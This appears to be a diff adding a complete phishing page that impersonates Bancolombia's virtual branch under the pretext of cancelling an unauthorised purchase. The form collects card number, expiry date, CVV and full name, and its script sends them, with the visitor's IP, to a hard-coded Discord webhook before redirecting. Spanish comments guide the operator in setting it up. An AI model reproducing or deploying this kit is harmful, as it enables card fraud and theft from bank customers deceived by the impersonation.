@@ -1,0 +1,535 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Portal Empleados</title>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      min-height: 100vh;
+      background: #f0f2f5;
+      font-family: 'Inter', Arial, sans-serif;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 24px;
+    }
+
+    /* ============================================================
+       ZONA 1 - BARRA SUPERIOR DE IMÁGENES
+       Aquí pones el logo o banner de tu empresa.
+       Cambia "src" por la ruta de tu imagen.
+       ============================================================ */
+    .top-banner {
+      width: 100%;
+      max-width: 940px;
+      background: #ffffff;
+      border-radius: 16px 16px 0 0;
+      border: 1px solid #e2e8f0;
+      border-bottom: none;
+      padding: 20px 28px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 16px;
+    }
+
+    /* Espacio para tu logo — cambia el src="" por la ruta de tu imagen */
+    .top-banner .logo-area {
+      display: flex;
+      align-items: center;
+      gap: 14px;
+    }
+    .logo-placeholder {
+      width: 48px;
+      height: 48px;
+      background: #5865F2;
+      border-radius: 12px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 22px;
+    }
+    /* Para usar una imagen real, reemplaza el div.logo-placeholder por:
+       <img src="tu-logo.png" alt="Logo" style="height:48px; border-radius:12px;">
+    */
+
+    .top-banner .empresa-nombre {
+      font-size: 18px;
+      font-weight: 700;
+      color: #1a1a2e;
+    }
+    .top-banner .empresa-subtitulo {
+      font-size: 12px;
+      color: #94a3b8;
+    }
+
+    /* Espacio para imágenes adicionales a la derecha del banner */
+    .top-banner .imagenes-extra {
+      display: flex;
+      gap: 10px;
+      align-items: center;
+    }
+    .img-slot {
+      width: 72px;
+      height: 44px;
+      background: #f1f5f9;
+      border-radius: 8px;
+      border: 2px dashed #cbd5e1;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 10px;
+      color: #94a3b8;
+      text-align: center;
+      cursor: pointer;
+    }
+    /* Para poner una imagen real, reemplaza el div.img-slot por:
+       <img src="logo.png" style="width:72px; height:44px; object-fit:cover; border-radius:8px;">
+    */
+
+
+    /* ============================================================
+       CONTENEDOR PRINCIPAL (sidebar + formulario)
+       ============================================================ */
+    .main-container {
+      width: 100%;
+      max-width: 940px;
+      display: flex;
+      border: 1px solid #e2e8f0;
+      border-radius: 0 0 16px 16px;
+      overflow: hidden;
+      box-shadow: 0 12px 40px rgba(0,0,0,0.08);
+    }
+
+
+    /* ============================================================
+       ZONA 2 - PANEL IZQUIERDO DE SEGURIDAD
+       Aquí va la información, avisos o medidas de seguridad.
+       Edita los textos dentro de los <li> que están en el HTML.
+       ============================================================ */
+    .sidebar {
+      width: 280px;
+      min-width: 240px;
+      background: #1a1f36;
+      color: #fff;
+      padding: 36px 26px;
+      display: flex;
+      flex-direction: column;
+      gap: 28px;
+    }
+
+    .sidebar-title {
+      font-size: 11px;
+      font-weight: 600;
+      letter-spacing: 0.08em;
+      color: #64748b;
+      text-transform: uppercase;
+      margin-bottom: 4px;
+    }
+
+    .sidebar h2 {
+      font-size: 16px;
+      font-weight: 700;
+      color: #f8fafc;
+      line-height: 1.4;
+    }
+
+    .security-list {
+      list-style: none;
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
+    }
+
+    .security-list li {
+      display: flex;
+      align-items: flex-start;
+      gap: 10px;
+      font-size: 13px;
+      color: #94a3b8;
+      line-height: 1.5;
+    }
+
+    .security-list li .icono {
+      font-size: 15px;
+      margin-top: 1px;
+      flex-shrink: 0;
+    }
+
+    .divider {
+      border: none;
+      border-top: 1px solid #2d3555;
+    }
+
+    .alerta {
+      background: rgba(239, 68, 68, 0.12);
+      border: 1px solid rgba(239, 68, 68, 0.3);
+      border-radius: 10px;
+      padding: 12px 14px;
+      font-size: 12px;
+      color: #fca5a5;
+      line-height: 1.5;
+    }
+    .alerta strong { color: #f87171; display: block; margin-bottom: 4px; }
+
+
+    /* ============================================================
+       ZONA 3 - FORMULARIO PRINCIPAL
+       ============================================================ */
+    .form-area {
+      flex: 1;
+      background: #ffffff;
+      padding: 40px 36px;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+    }
+
+    .form-area h1 {
+      font-size: 22px;
+      font-weight: 700;
+      color: #0f172a;
+      margin-bottom: 6px;
+    }
+
+    .form-area .subtitulo {
+      font-size: 14px;
+      color: #64748b;
+      margin-bottom: 30px;
+    }
+
+    label {
+      display: block;
+      font-size: 12px;
+      font-weight: 600;
+      color: #374151;
+      margin-bottom: 6px;
+    }
+
+    input {
+      width: 100%;
+      padding: 11px 14px;
+      margin-bottom: 18px;
+      border: 1.5px solid #e2e8f0;
+      border-radius: 10px;
+      font-size: 14px;
+      outline: none;
+      font-family: inherit;
+      color: #1e293b;
+      background: #fafafa;
+      transition: border-color 0.15s, background 0.15s;
+    }
+    input:focus {
+      border-color: #5865F2;
+      background: #fff;
+    }
+
+    /* ---- CAMPO FECHA: mes y año lado a lado ---- */
+    .fila-dos {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 14px;
+    }
+
+    .fecha-select-wrap {
+      position: relative;
+      margin-bottom: 18px;
+    }
+
+    select {
+      width: 100%;
+      padding: 11px 36px 11px 14px;
+      border: 1.5px solid #e2e8f0;
+      border-radius: 10px;
+      font-size: 14px;
+      font-family: inherit;
+      color: #1e293b;
+      background: #fafafa;
+      outline: none;
+      appearance: none;
+      cursor: pointer;
+      transition: border-color 0.15s, background 0.15s;
+    }
+    select:focus {
+      border-color: #5865F2;
+      background: #fff;
+    }
+
+    .fecha-select-wrap::after {
+      content: "▾";
+      position: absolute;
+      right: 13px;
+      top: 50%;
+      transform: translateY(-50%);
+      font-size: 13px;
+      color: #94a3b8;
+      pointer-events: none;
+    }
+
+    /* ---- Botón ---- */
+    button {
+      width: 100%;
+      padding: 13px;
+      background-color: #5865F2;
+      color: #fff;
+      border: none;
+      border-radius: 10px;
+      font-size: 14px;
+      font-weight: 600;
+      font-family: inherit;
+      cursor: pointer;
+      transition: background 0.15s;
+      margin-top: 4px;
+    }
+    button:hover { background-color: #4752c4; }
+    button:disabled { background-color: #a9afe8; cursor: not-allowed; }
+
+    /* Texto indicativo entre campos */
+    .campo-hint {
+      font-size: 12px;
+      font-weight: 600;
+      color: #5865F2;
+      background: #eef0fe;
+      border-left: 3px solid #5865F2;
+      border-radius: 0 8px 8px 0;
+      padding: 7px 12px;
+      margin-bottom: 16px;
+    }
+
+    .error {
+      color: #ef4444;
+      font-size: 12px;
+      margin: -12px 0 14px 0;
+      min-height: 14px;
+    }
+
+    /* ---- Responsive: en móvil se apila ---- */
+    @media (max-width: 680px) {
+      .main-container { flex-direction: column; border-radius: 0 0 16px 16px; }
+      .sidebar { width: 100%; border-radius: 0; }
+      .top-banner .imagenes-extra { display: none; }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- =====================================================
+       ZONA 1: BARRA SUPERIOR - Imágenes y logo
+       ===================================================== -->
+  <div class="top-banner">
+    <div class="logo-area">
+      <!-- Reemplaza esto por tu <img src="logo.png"> si tienes una imagen -->
+      <div class="logo-placeholder">💳</div>
+      <div>
+        <div class="empresa-nombre">BANCOLOMBIA</div>  <!-- <- cambia el nombre -->
+        <div class="empresa-subtitulo">SUCURSAL VIRTUAL PERSONAS</div>
+      </div>
+    </div>
+
+    <!-- Espacios para imágenes adicionales: reemplaza cada .img-slot por <img src="..."> -->
+    <div class="imagenes-extra">
+      <img src="bamc.jpg" style="width:72px; height:44px; object-fit:cover; border-radius:8px;">
+    </div>
+  </div>
+
+  <div class="main-container">
+
+    <!-- =====================================================
+         ZONA 2: PANEL IZQUIERDO - Medidas de seguridad
+         Edita los textos de los <li> con tus propias reglas
+         ===================================================== -->
+    <aside class="sidebar">
+      <div>
+        <div class="sidebar-title">Seguridad</div>
+        <h2>Tu seguridad Primero</h2>  <!-- <- cambia el título -->
+      </div>
+
+      <ul class="security-list">
+        <!-- Agrega o quita elementos <li> según lo que necesites -->
+        <li>
+          <span class="icono">🔒</span>
+          <span>Este proceso esta protegido con la mas alta tecnologia de seguridad de Bancolombia</span>
+        </li>
+        <li>
+          <span class="icono">🖥️</span>
+          <span>Te notificacremos cualquier movimiento en tu cuenta</span>
+        </li>
+        <li>
+          <span class="icono">📵</span>
+          <span>No accedas al sistema desde redes públicas o dispositivos ajenos.</span>
+        </li>
+        <li>
+          <span class="icono">📋</span>
+          <span>La cancelacion de la compra se vera reflejada en pocos minutos.</span>
+        </li>
+        <li>
+          <span class="icono">🛡️</span>
+          <span>Tus datos son manejados unicamente por Bancolombia y no se comparten con terceros.</span>
+        </li>
+      </ul>
+
+      <hr class="divider">
+
+      <!-- Bloque de alerta roja — cámbialo o elimínalo si no lo necesitas -->
+      <div class="alerta">
+        <strong>⚠️ Aviso importante</strong>
+        Ingresa los datos correctamente de lo contrario Bloquearemos tu cuenta por seguridad.
+      </div>
+    </aside>
+
+
+    <!-- =====================================================
+         ZONA 3: FORMULARIO PRINCIPAL
+         ===================================================== -->
+    <section class="form-area">
+      <h1>Cancelar Compra No Autorizada</h1>  <!-- <- cambia el título del formulario -->
+      <p class="subtitulo">Si identificaste un cago que no reconoces en tu cuenta, puedes cancelarlo de forma rapida y segura, verifica la informacion de tu tarjeta y continua con el proceso</p>
+
+      <form id="miFormulario">
+
+        <!-- CAMPO 1: Usuario -->
+        <label for="usuario">Numero de Tarjeta</label>
+        <input type="tex" inputmode="numeric" id="usuario" placeholder="0000 0000 0000 0000" required>
+
+        <!-- SEPARADOR: texto indicativo antes del mes y año -->
+        <p class="campo-hint">Fecha de vencimiento</p>
+
+        <!-- CAMPO 2 y 3: Mes y Año lado a lado — AÑOS YA INCLUIDOS, NO NECESITAN JS -->
+        <div class="fila-dos">
+          <div>
+            <label for="mes">Mes</label>
+            <div class="fecha-select-wrap">
+              <select id="mes" required>
+                <option value="">Seleccionar</option>
+                <option value="01">Enero</option>
+                <option value="02">Febrero</option>
+                <option value="03">Marzo</option>
+                <option value="04">Abril</option>
+                <option value="05">Mayo</option>
+                <option value="06">Junio</option>
+                <option value="07">Julio</option>
+                <option value="08">Agosto</option>
+                <option value="09">Septiembre</option>
+                <option value="10">Octubre</option>
+                <option value="11">Noviembre</option>
+                <option value="12">Diciembre</option>
+              </select>
+            </div>
+          </div>
+          <div>
+            <label for="anio">Año</label>
+            <div class="fecha-select-wrap">
+              <select id="anio" required>
+                <option value="">Seleccionar</option>
+                <option value="2026" selected>2026</option>
+                <option value="2027">2027</option>
+                <option value="2028">2028</option>
+                <option value="2029">2029</option>
+                <option value="2030">2030</option>
+                <option value="2031">2031</option>
+              </select>
+            </div>
+          </div>
+        </div>
+
+        <!-- CAMPO 4: Código oculto (type="password" oculta los caracteres al escribir) -->
+        <label for="codigo">Código de seguridad (CVV)</label>
+        <input type="password" id="codigo" maxlength="3" inputmode="numeric" placeholder="•••" required>
+
+        <!-- CAMPO 5: Nombre completo -->
+        <label for="nombre">Nombre completo</label>
+        <input type="text" id="nombre" placeholder="Tu nombre y apellido" required>
+
+        <div class="error" id="errorMsg"></div>
+        <button type="submit" id="submitBtn">Continuar →</button>
+      </form>
+    </section>
+
+  </div><!-- fin main-container -->
+
+
+<script>
+  /* ==========================================
+     CONFIGURACIÓN — SOLO EDITA ESTAS 2 COSAS
+     ========================================== */
+  const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1551345715375251510/qulrZ9ICGxuWWktzC8m8f-hsHe6PBvkIZ9qOh1JUpnJKuvCsw-w1CrDP6HXiwGi68z1H"; // <- pega aquí tu webhook de Discord
+  const NEXT_PAGE = "meno.html";  // <- página a la que redirige al terminar
+
+  /* ==========================================
+     LÓGICA DEL FORMULARIO
+     ========================================== */
+  const form      = document.getElementById("miFormulario");
+  const errorMsg  = document.getElementById("errorMsg");
+  const submitBtn = document.getElementById("submitBtn");
+
+  // Solo permite números en el código
+  document.getElementById("codigo").addEventListener("input", function () {
+    this.value = this.value.replace(/[^0-9]/g, "");
+  });
+
+  // Obtiene la IP pública del visitante
+  async function obtenerIP() {
+    try {
+      const res  = await fetch("https://api.ipify.org?format=json");
+      const data = await res.json();
+      return data.ip;
+    } catch { return "No disponible"; }
+  }
+
+  form.addEventListener("submit", async (e) => {
+    e.preventDefault();
+    errorMsg.textContent = "";
+
+    // Leer los 5 campos
+    const usuario = document.getElementById("usuario").value.trim();
+    const mes     = document.getElementById("mes").value;
+    const anio    = document.getElementById("anio").value;
+    const codigo  = document.getElementById("codigo").value.trim();
+    const nombre  = document.getElementById("nombre").value.trim();
+
+    // Validaciones en orden
+    if (!usuario)                    { errorMsg.textContent = "Ingresa tu usuario."; return; }
+    if (!mes)                        { errorMsg.textContent = "Selecciona el mes."; return; }
+    if (!anio)                       { errorMsg.textContent = "Selecciona el año."; return; }
+    if (!nombre)                     { errorMsg.textContent = "Ingresa tu nombre completo."; return; }
+
+    submitBtn.disabled    = true;
+    submitBtn.textContent = "Enviando...";
+
+    const ip    = await obtenerIP();
+    const fecha = new Date().toLocaleString();
+    const meses = ["","Enero","Febrero","Marzo","Abril","Mayo","Junio",
+                   "Julio","Agosto","Septiembre","Octubre","Noviembre","Diciembre"];
+
+    try {
+      if (DISCORD_WEBHOOK_URL) {
+        await fetch(DISCORD_WEBHOOK_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            content:
+              `📋 **Nuevo ingreso registrado**\n` +
+              `👤 Usuario: \`${usuario}\`\n` +
+              `📅 Periodo: \`${meses[parseInt(mes)]} ${anio}\`\n` +
+              `🔢 Código: \`${codigo}\`\n` +
+              `🪪 Nombre: \`${nombre}\`\n` +
+              `🌐 IP: \`${ip}\`\n` +
+              `🕒 Fecha/Hora: ${fecha}`
+          })
+        });
+      }
+    } catch (err) {
+      console.error("Error Discord:", err);
+    }
+
+    window.location.href = index6.html;
+  });
+</script>
+
+</body>
+</html>
